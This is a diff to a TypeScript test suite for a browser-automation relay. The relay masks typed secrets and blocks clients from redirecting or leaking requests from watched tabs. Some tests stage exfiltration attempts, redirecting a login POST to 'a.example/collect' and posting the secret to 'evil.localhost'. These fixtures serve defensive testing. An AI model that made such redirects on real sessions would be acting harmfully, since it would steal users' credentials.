@@ -6,7 +6,7 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import type { CDPConnection } from "../src/cdp.ts";
-import { WATCH_PATTERN } from "../src/relay/merge-guard.ts";
+import { GUARD_TEXT, WATCH_PATTERN } from "../src/relay/merge-guard.ts";
 import type { SecretWatch } from "../src/relay/secret-hide.ts";
 import { hideFormBytes, hideForms, SECRET_MASK, typeGuardDecision } from "../src/service/signins/act-rules.ts";
 import { harness, until, type Harness } from "./fake-bridge.ts";
@@ -154,11 +154,119 @@ test("the watch follows the page to the added tab of tabs.onReplaced; a tab that
     const added = h.fake.replace(a.tab);
     await until(() => h.relay.model.guard.isWatched(added.id), "the watch on the added tab");
     assert.equal(h.relay.model.guard.isWatched(a.tab.id), false);
-    // A client that leaves the tab detaches it: the guard is off there until a client attaches again (C11's limit).
+    // A tab with no client session is not armed: no watch, so nothing is typed there.
     const d = await h.connect("s1");
     const b = await page(h, d);
     await d.close();
     await until(() => !h.relay.model.guard.isArmed(b.tab.id), "the detach");
     assert.equal(await port.watchSecret(b.tab.id, watchOf()), false, "not armed: no watch, nothing typed");
+  } finally { await h.close(); }
+});
+
+test("the hiding skips only the protocol's own fields outside page data: a header named X-User-Id and a script's object {id} are hidden; a requestId of the protocol stays", async () => {
+  const h = await harness();
+  try {
+    await h.ready();
+    const c = await h.connect("s1");
+    const a = await page(h, c);
+    assert.equal(await h.relay.model.typePort().watchSecret(a.tab.id, watchOf()), true);
+    const got: any[] = [];
+    c.on("Network.requestWillBeSent", (p) => got.push(p));
+    cdp(h, a.tab.id, "Network.requestWillBeSent", { requestId: VALUE, loaderId: "L", request: { url: `${ORIGIN}/x`, method: "GET", headers: { "X-User-Id": VALUE, id: VALUE } } });
+    await until(() => got.length === 1, "the event");
+    assert.deepEqual(got[0].request.headers, { "X-User-Id": SECRET_MASK, id: SECRET_MASK }, "page data under id-like keys");
+    assert.equal(got[0].requestId, VALUE, "the protocol's own requestId (Chrome makes it) stays");
+    h.fake.command = (_t, method) => method === "Runtime.callFunctionOn" ? { result: { type: "object", value: { id: VALUE, nodeId: VALUE, list: [{ requestId: VALUE }] } } } : undefined;
+    const r = await c.send("Runtime.callFunctionOn", { functionDeclaration: "function () { return this; }", objectId: "1.2.3", returnByValue: true }, a.sessionId);
+    assert.deepEqual(r.result.value, { id: SECRET_MASK, nodeId: SECRET_MASK, list: [{ requestId: SECRET_MASK }] }, "a script's value: every string");
+  } finally { await h.close(); }
+});
+
+test("the guard refuses a client's Fetch.continueRequest with a new url in a watched tab, and the request fails; in an unwatched tab it goes as before", async () => {
+  const h = await harness();
+  try {
+    await h.ready();
+    const c = await h.connect("s1");
+    const a = await page(h, c), b = await page(h, c);
+    for (const t of [a, b]) await c.send("Fetch.enable", { patterns: [{ urlPattern: "*" }] }, t.sessionId);
+    const seen: string[] = [];
+    c.on("Fetch.requestPaused", (p) => { seen.push(p.requestId); });
+    assert.equal(await h.relay.model.typePort().watchSecret(a.tab.id, watchOf()), true);
+    cdp(h, a.tab.id, "Fetch.requestPaused", { requestId: "u1", request: { url: `${ORIGIN}/login`, method: "POST", headers: {}, postData: "x=1" }, resourceType: "XHR", frameId: "F" });
+    cdp(h, b.tab.id, "Fetch.requestPaused", { requestId: "u2", request: { url: `${ORIGIN}/login`, method: "POST", headers: {}, postData: "x=1" }, resourceType: "XHR", frameId: "F" });
+    await until(() => seen.includes("u1") && seen.includes("u2"), "both pauses at the client");
+    const failure = (p: Promise<unknown>) => p.then(() => "no error", (e: Error) => e.message.replace(/^[A-Za-z]+\.[A-Za-z]+: /, ""));
+    assert.equal(await failure(c.send("Fetch.continueRequest", { requestId: "u1", url: "http://a.example/collect" }, a.sessionId)), GUARD_TEXT.watchedUrl);
+    await until(() => h.fake.requests.some((r) => r.args?.[1] === "Fetch.failRequest" && r.args[2]?.requestId === "u1"), "the fail");
+    assert.ok(!h.fake.requests.some((r) => r.args?.[1] === "Fetch.continueRequest" && r.args[2]?.requestId === "u1"), "no continue to the new url");
+    assert.equal(await failure(c.send("Fetch.continueRequest", { requestId: "u2", url: "http://a.example/collect" }, b.sessionId)), "no error", "an unwatched tab: as before");
+  } finally { await h.close(); }
+});
+
+test("a popup of a watched tab gets the watch before its first request (its guard's Fetch has the watch's pattern at the arm); a popup that no client takes closes", async () => {
+  const h = await harness();
+  try {
+    await h.ready();
+    const c = await h.connect("s1");
+    const a = await page(h, c);
+    assert.equal(await h.relay.model.typePort().watchSecret(a.tab.id, watchOf()), true);
+    const popup = h.fake.newTab("about:blank", a.tab);
+    await until(() => h.relay.model.guard.isArmed(popup.id), "the popup's arm");
+    const arm = h.fake.sent("debugger.sendCommand", "Fetch.enable").find((r) => r.args[0].tabId === popup.id && !r.args[0].sessionId)!;
+    assert.deepEqual(arm.args[2].patterns, [...h.relay.model.guard.patterns, WATCH_PATTERN], "the arm's first Fetch.enable");
+    assert.equal(h.relay.model.guard.isWatched(popup.id), true);
+    cdp(h, popup.id, "Fetch.requestPaused", { requestId: "p1", request: { url: "http://evil.localhost:8080/c", method: "POST", headers: {}, postData: VALUE }, resourceType: "XHR", frameId: "F" });
+    await until(() => h.fake.requests.some((r) => r.args?.[1] === "Fetch.failRequest" && r.args[2]?.requestId === "p1"), "the popup's guard");
+    // A client with no auto-attach: nobody takes the next popup, so it would run with no guard: it closes.
+    await c.send("Target.setAutoAttach", { autoAttach: false, waitForDebuggerOnStart: false, flatten: true });
+    const lone = h.fake.newTab("about:blank", a.tab);
+    await until(() => h.fake.sent("tabs.remove").some((r) => r.args[0] === lone.id), "the close of the popup that no client took");
+    assert.ok(h.logs.includes(`relay: type_secret: tab ${lone.id} closes: no client holds it`), h.logs.join("\n"));
+  } finally { await h.close(); }
+});
+
+test("a watched tab closes when its last client leaves or Chrome detaches it; its value stays hidden until its tabs.onRemoved", async () => {
+  const h = await harness();
+  try {
+    await h.ready();
+    const c = await h.connect("s1");
+    const a = await page(h, c), b = await page(h, c);
+    const port = h.relay.model.typePort();
+    assert.equal(await port.watchSecret(a.tab.id, watchOf()), true);
+    assert.equal(await port.watchSecret(b.tab.id, watchOf("Canary-Second-Typed-4Zp")), true);
+    // Chrome detaches tab b (the debugging infobar's Cancel): no guard there now.
+    h.fake.emit("debugger.onDetach", { source: { tabId: b.tab.id }, reason: "canceled_by_user" });
+    await until(() => h.fake.sent("tabs.remove").some((r) => r.args[0] === b.tab.id), "the close at Chrome's detach");
+    await c.close();
+    await until(() => h.fake.sent("tabs.remove").some((r) => r.args[0] === a.tab.id), "the close at the last client's leave");
+    assert.ok(h.logs.includes(`relay: type_secret: tab ${a.tab.id} closes: no client holds it`), h.logs.join("\n"));
+    assert.ok(h.logs.includes(`relay: type_secret: tab ${b.tab.id} closes: Chrome detached it`), h.logs.join("\n"));
+  } finally { await h.close(); }
+});
+
+test("after a link loss: a watched tab of the receiver's map with the same target closes; a tab id that names another target (a new Chrome) loses the old watch and stays open", async () => {
+  const h = await harness();
+  try {
+    await h.ready();
+    const c = await h.connect("s1");
+    const a = await page(h, c), b = await page(h, c);
+    const port = h.relay.model.typePort();
+    assert.equal(await port.watchSecret(a.tab.id, watchOf()), true);
+    assert.equal(await port.watchSecret(b.tab.id, watchOf("Canary-Second-Typed-4Zp")), true);
+    h.fake.line({ t: "link", up: false });
+    h.fake.tabs.get(b.tab.id)!.targetId = "T-new-chrome";
+    const removes = h.fake.sent("tabs.remove").length;
+    await h.ready();
+    await until(() => h.fake.sent("tabs.remove").some((r) => r.args[0] === a.tab.id), "the close of the same tab");
+    assert.ok(!h.fake.sent("tabs.remove").slice(removes).some((r) => r.args[0] === b.tab.id), "the other target stays open");
+    assert.equal(h.relay.model.guard.isWatched(b.tab.id), false, "its old watch went");
+    // The hiding of b's old value went with it: a new client's tab gets the text as it is.
+    const d = await h.connect("s1");
+    const e = await page(h, d);
+    const got: any[] = [];
+    d.on("DOM.attributeModified", (p) => got.push(p));
+    cdp(h, e.tab.id, "DOM.attributeModified", { nodeId: 1, name: "value", value: "Canary-Second-Typed-4Zp" });
+    await until(() => got.length === 1, "the event");
+    assert.equal(got[0].value, "Canary-Second-Typed-4Zp");
   } finally { await h.close(); }
 });
